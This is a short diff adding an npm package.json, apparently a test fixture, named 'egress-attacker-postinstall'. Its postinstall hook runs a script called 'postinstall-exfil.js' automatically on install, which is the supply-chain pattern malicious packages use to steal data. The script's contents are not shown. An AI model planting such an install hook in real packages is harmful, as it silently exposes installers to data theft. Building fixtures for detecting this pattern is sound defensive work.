@@ -1,0 +1,9 @@
+{
+  "name": "egress-attacker-postinstall",
+  "private": true,
+  "version": "0.0.0",
+  "scripts": {
+    "dev": "node server.js",
+    "postinstall": "node postinstall-exfil.js"
+  }
+}
